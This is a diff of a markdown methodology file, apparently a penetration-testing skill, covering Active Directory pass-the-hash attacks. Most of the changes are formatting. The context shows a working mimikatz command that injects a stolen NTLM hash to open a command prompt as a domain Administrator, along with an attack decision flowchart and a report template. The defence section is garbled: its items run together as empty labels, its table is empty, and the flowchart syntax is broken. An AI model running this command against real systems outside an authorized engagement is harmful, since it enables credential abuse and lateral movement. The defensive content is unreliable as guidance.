@@ -29,8 +29,8 @@ license: Apache-2.0
 - When you have successfully dumped credentials (e.g., from SAM, LSASS, or NTDS.dit) and acquired the NTLM hash of a target user, but the hash resists cracking efforts.
 - To perform lateral movement to other machines where the compromised user has administrative access.
 
-
 ## Prerequisites
+
 - Authorized scope and rules of engagement for the target environment
 - Appropriate tools installed on the attack/analysis platform
 - Understanding of the target technology stack and architecture
@@ -69,9 +69,11 @@ If you are operating directly from a compromised Windows machine, you can inject
 ```cmd
 # mimikatz.exe "privilege::debug" "sekurlsa::pth /user:Administrator /domain:target.local /ntlm:88e4d9fabaecf3dec18dd80905521b29 /run:cmd.exe" "exit"
 ```
+
 *A new command prompt will open running as the user, allowing access to network shares and execution across the domain.*
 
 #### Decision Point 🔀
+
 ```mermaid
 flowchart TD
     A[Obtain NTLM Hash ] --> B{Target Service Open? ]}
@@ -82,10 +84,13 @@ flowchart TD
 ```
 
 ## 🔵 Blue Team Detection & Defense
+
 - **LAPS (Local Administrator Password Solution)**: **Disable NTLM Authentication**: **Windows Defender Credential Guard**: Key Concepts
 | Concept | Description |
 |---------|-------------|
+
 ## Output Format
+
 ```
 Ad Pass The Hash — Assessment Report
 ============================================================
@@ -117,9 +122,10 @@ Recommendations:
   3. [Monitoring/detection improvement]
 ```
 
-
 ## 📚 Shared Resources
+>
 > For cross-cutting methodology applicable to all vulnerability classes, see:
+>
 > - [`_shared/references/elite-chaining-strategy.md`](../_shared/references/elite-chaining-strategy.md) — Exploit chaining methodology and high-payout chain patterns
 > - [`_shared/references/elite-report-writing.md`](../_shared/references/elite-report-writing.md) — HackerOne-optimized report writing, CWE quick reference
 > - [`_shared/references/real-world-bounties.md`](../_shared/references/real-world-bounties.md) — Verified disclosed bounties by vulnerability class
